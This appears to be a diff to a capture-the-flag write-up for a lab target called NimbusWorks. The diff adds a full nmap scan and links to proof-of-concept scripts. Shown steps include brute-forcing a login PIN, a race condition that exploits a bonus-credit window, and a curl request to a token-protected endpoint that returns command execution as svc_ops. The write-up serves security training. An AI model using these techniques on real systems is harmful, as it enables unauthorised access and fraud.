@@ -11,10 +11,16 @@ NimbusWorks is a GraphQL web app on 8080 with a support assistant behind a four 
 ## Recon
 
 ```bash
-$ nmap -Pn -p- --min-rate 2000 -T4 10.10.100.234
+# Nmap 7.98 scan initiated Sun Dec 13 15:27:53 2026 as: nmap -Pn -p- --min-rate 2000 -T4 -oN nmap_full.txt 10.10.96.206
+Warning: 10.10.96.206 giving up on port because retransmission cap hit (6).
+Nmap scan report for 10.10.96.206
+Host is up (0.21s latency).
+Not shown: 65459 closed tcp ports (conn-refused), 74 filtered tcp ports (no-response)
 PORT     STATE SERVICE
 8080/tcp open  http-proxy
 8081/tcp open  blackice-icecap
+
+# Nmap done at Sun Dec 13 15:28:46 2026 -- 1 IP address (1 host up) scanned in 52.72 seconds
 ```
 
 Two web services. The app on 8080 names itself on the login page, and the service on 8081 wants a token before it will talk.
@@ -80,6 +86,8 @@ $ python3 brute_pin.py
 [*] Bruting user: bob.martinez
 [+] FOUND (302): bob.martinez:0001
 ```
+
+<strong>Download:</strong> [brute_pin.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/nimbusworks/brute_pin.py)
 
 The PIN is 0001 on this spawn and the session cookie is set by the redirect. We are in the dashboard as bob.
 
@@ -151,6 +159,8 @@ round 1: cumulative successes=16 balance=500
 $ # 16 concurrent claims landed inside the 0.35s BONUS_DELAY window
 ```
 
+<strong>Download:</strong> [fire_virgin.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/nimbusworks/fire_virgin.py)
+
 Sixteen writes landed inside one window. The per-response balance field still shows 500, but sixteen credits of 500 is 8000, and that is the price of the ops upgrade. The buyOpsAccess mutation returned a URL and a long lived token.
 
 ```bash
@@ -174,6 +184,8 @@ $ curl -s -X POST "http://10.10.100.234:8081/profile.php?token=3f82cde4e2cac53f5
 uid=1001(svc_ops) gid=1001(svc_ops)
 nestcon{nimbusworks_user_c3fbe9dc5961}
 ```
+
+<strong>Download:</strong> [payload.b64](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/nimbusworks/payload.b64)
 
 The import returns the command output in the response. We are svc_ops and the user flag is in that account's home directory.
 
